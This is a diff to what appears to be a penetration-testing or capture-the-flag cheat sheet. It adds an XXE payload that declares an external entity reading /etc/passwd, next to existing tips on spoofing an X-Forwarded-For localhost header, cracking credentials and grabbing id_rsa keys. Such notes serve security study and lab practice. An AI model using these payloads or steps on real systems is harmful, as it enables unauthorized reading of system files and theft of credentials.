@@ -103,6 +103,12 @@ To search for zip, backup files:
 Add "X-Forwarded-for:localhost" and use proxy (burp suite)
 `"X-Forwarded-for:localhost"`
 
+### XXE (XML External Entity) vulnerability
+```
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY example SYSTEM "file:///etc/passwd"> ]>
+```
+
 ### get creadentials info
 1. crack username and credentials (hash or password)
 2. get id_rsa 
